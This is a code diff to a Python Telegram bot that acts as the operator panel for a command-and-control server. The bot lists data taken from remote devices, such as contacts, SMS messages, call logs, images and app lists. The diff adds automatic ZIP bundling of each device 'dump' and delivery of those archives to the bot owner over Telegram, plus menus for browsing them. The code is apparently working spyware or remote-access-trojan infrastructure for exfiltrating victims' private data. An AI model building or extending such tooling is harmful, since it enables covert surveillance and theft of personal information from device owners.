@@ -203,9 +203,20 @@ class C2Client:
             body["params"] = params
         return await self._json("POST", "/api/command", json=body)
 
-    async def artifacts(self, limit: int = 12) -> list[dict[str, Any]]:
-        data = await self._json("GET", "/api/artifacts", params={"limit": limit})
+    async def artifacts(
+        self, limit: int = 12, kind: str | None = None
+    ) -> list[dict[str, Any]]:
+        params: dict[str, Any] = {"limit": limit}
+        if kind:
+            params["kind"] = kind
+        data = await self._json("GET", "/api/artifacts", params=params)
         return data["artifacts"]
+
+    async def bundle(self, device_key: str) -> dict[str, Any]:
+        """Package the device's latest dump; the server also sends it here."""
+        return await self._json(
+            "POST", f"/api/devices/{quote(device_key, safe='')}/bundle"
+        )
 
     async def download(self, artifact_id: int) -> tuple[bytes, str, str]:
         try:
@@ -434,9 +445,68 @@ def device_card(payload: dict[str, Any], key: str | None = None) -> InputRichMes
     return rich("".join(parts))
 
 
+_KIND_ICON = {
+    "contacts": "👤",
+    "sms": "💬",
+    "calllog": "📞",
+    "image": "🖼",
+    "apps": "📱",
+    "archive": "🗜",
+    "text": "📄",
+    "other": "📎",
+    "bundle": "📦",
+}
+
+
+def _files_back_row(target: str) -> list[InlineKeyboardButton]:
+    label = "📎 فایل‌های تکی" if target == "files:raw" else "📦 بسته‌ها"
+    return [InlineKeyboardButton(text=label, callback_data=target)]
+
+
+def bundles_view(
+    items: list[dict[str, Any]],
+) -> tuple[InputRichMessage, InlineKeyboardMarkup | None]:
+    """The default files screen: complete ZIP bundles, one per dump."""
+    bundles = [item for item in items if item.get("kind") == "bundle"][:8]
+    rows: list[list[InlineKeyboardButton]] = [_files_back_row("files:raw")]
+    if not bundles:
+        return (
+            rich(
+                "<h2>📁 فایل‌ها</h2>"
+                "<p>هنوز بسته‌ای ساخته نشده.</p>"
+                "<footer>بعد از هر دامپ، خودکار یک ZIP از تمام فایل‌هایش ساخته و برایت فرستاده می‌شود.</footer>"
+            ),
+            InlineKeyboardMarkup(inline_keyboard=rows),
+        )
+
+    table: list[str] = []
+    for item in bundles:
+        name = item.get("filename") or f"bundle_{item.get('id')}"
+        table.append(
+            f"<tr><td>📦 {esc(name)}</td>"
+            f"<td>{size(item.get('size_bytes'))}</td>"
+            f"<td>{ago(item.get('received_at'))}</td></tr>"
+        )
+        rows.append(
+            [
+                InlineKeyboardButton(
+                    text=f"📦 {name[:40]}", callback_data=f"file:{item.get('id')}"
+                )
+            ]
+        )
+    doc = rich(
+        f"<h2>📁 بسته‌های فایل ({len(bundles)})</h2>"
+        "<table bordered striped>"
+        "<tr><th>بسته</th><th>حجم</th><th>زمان</th></tr>" + "".join(table) + "</table>"
+    )
+    return doc, InlineKeyboardMarkup(inline_keyboard=rows)
+
+
 def files_view(
     items: list[dict[str, Any]],
 ) -> tuple[InputRichMessage, InlineKeyboardMarkup | None]:
+    """The raw file list, kept for uploads that never joined a command."""
+    back = InlineKeyboardMarkup(inline_keyboard=[_files_back_row("files:bundles")])
     if not items:
         return (
             rich(
@@ -444,29 +514,31 @@ def files_view(
                 "<p>هنوز فایلی نیامده.</p>"
                 "<footer>نتیجهٔ هر دستور به‌صورت فایل برمی‌گردد و اینجا ظاهر می‌شود.</footer>"
             ),
-            None,
+            back,
         )
 
     rows: list[str] = []
     buttons: list[list[InlineKeyboardButton]] = []
     for item in items:
         name = item.get("filename") or f"artifact_{item.get('id')}"
+        icon = _KIND_ICON.get(str(item.get("kind") or "other"), "📄")
         rows.append(
-            f"<tr><td>{esc(name)}</td>"
+            f"<tr><td>{icon} {esc(name)}</td>"
             f"<td>{size(item.get('size_bytes'))}</td>"
             f"<td>{ago(item.get('received_at'))}</td></tr>"
         )
         buttons.append(
             [
                 InlineKeyboardButton(
-                    text=f"📄 {name[:40]}",
+                    text=f"{icon} {name[:40]}",
                     callback_data=f"file:{item.get('id')}",
                 )
             ]
         )
+    buttons.append(_files_back_row("files:bundles"))
 
     doc = rich(
-        f"<h2>📁 فایل‌ها ({len(items)})</h2>"
+        f"<h2>📁 فایل‌های تکی ({len(items)})</h2>"
         "<table bordered striped>"
         "<tr><th>نام</th><th>حجم</th><th>زمان</th></tr>"
         + "".join(rows)
@@ -529,6 +601,13 @@ def command_keyboard(key: str) -> InlineKeyboardMarkup:
         for value, label in LIMITS.items()
     ]
     rows.append(limit_row)
+    rows.append(
+        [
+            InlineKeyboardButton(
+                text="📦 ساخت ZIP از دامپ آخر", callback_data=f"zip:{key}"
+            )
+        ]
+    )
     rows.append([InlineKeyboardButton(text="⬅️ بازگشت", callback_data="devs")])
     return InlineKeyboardMarkup(inline_keyboard=rows)
 
@@ -702,6 +781,26 @@ async def edit_rich(
             raise
     for chunk in chunks[1:]:
         await message.answer(chunk)
+
+
+_active_bot: Bot | None = None
+
+
+async def deliver_archive(path: Path, caption: str = "") -> bool:
+    """Send a finished ZIP to the owner. False when the bot is not running."""
+    bot = _active_bot
+    if bot is None:
+        return False
+    try:
+        await bot.send_document(
+            OWNER_ID,
+            BufferedInputFile(path.read_bytes(), filename=path.name),
+            caption=caption[:1024] or None,
+        )
+        return True
+    except TelegramAPIError as exc:
+        log.warning("archive delivery failed (%s)", exc)
+        return False
 
 
 async def send_artifact(message: Message, c2: C2Client, artifact_id: int) -> None:
@@ -935,8 +1034,42 @@ async def on_cmd_direct(
 @dp.message(Command("files"))
 @dp.message(F.text == BTN_FILES)
 async def on_files(message: Message, c2: C2Client) -> None:
-    doc, markup = files_view(await c2.artifacts())
+    doc, markup = bundles_view(await c2.artifacts(8, kind="bundle"))
     await answer_rich(message, doc, markup)
+
+
+@dp.callback_query(F.data == "files:raw")
+async def on_files_raw(callback: CallbackQuery, c2: C2Client) -> None:
+    doc, markup = files_view(await c2.artifacts(12))
+    if callback.message is not None:
+        await edit_rich(callback.message, doc, markup)
+    await callback.answer()
+
+
+@dp.callback_query(F.data == "files:bundles")
+async def on_files_bundles(callback: CallbackQuery, c2: C2Client) -> None:
+    doc, markup = bundles_view(await c2.artifacts(8, kind="bundle"))
+    if callback.message is not None:
+        await edit_rich(callback.message, doc, markup)
+    await callback.answer()
+
+
+@dp.callback_query(F.data.startswith("zip:"))
+async def on_zip(callback: CallbackQuery, c2: C2Client) -> None:
+    key = (callback.data or "").split(":", 1)[1]
+    await callback.answer("در حال ساخت ZIP…")
+    result = await c2.bundle(key)
+    if callback.message is None:
+        return
+    archives = result.get("archives") or []
+    if not archives:
+        await callback.message.answer("📦 چیز جدیدی برای بسته‌بندی نیست.")
+        return
+    total = sum(int(a.get("bundled_files") or 0) for a in archives)
+    await callback.message.answer(
+        f"📦 {len(archives)} فایل ZIP ساخته شد ({total} فایل).\n"
+        "برای مالک ربات در تلگرام فرستاده شد و در /files ثبت است."
+    )
 
 
 @dp.callback_query(F.data.startswith("file:"))
@@ -975,7 +1108,10 @@ def make_bot() -> Bot:
 
 
 async def _run_once(base_url: str, api_token: str) -> None:
+    global _active_bot
+
     bot = make_bot()
+    _active_bot = bot
     c2 = C2Client(base_url, api_token)
     dp["c2"] = c2
     dp["operator_token"] = api_token
@@ -997,6 +1133,7 @@ async def _run_once(base_url: str, api_token: str) -> None:
         # install signal handlers or close a session it does not own.
         await dp.start_polling(bot, handle_signals=False, close_bot_session=False)
     finally:
+        _active_bot = None
         await c2.close()
         await bot.session.close()
         log.info("telegram bot stopped")
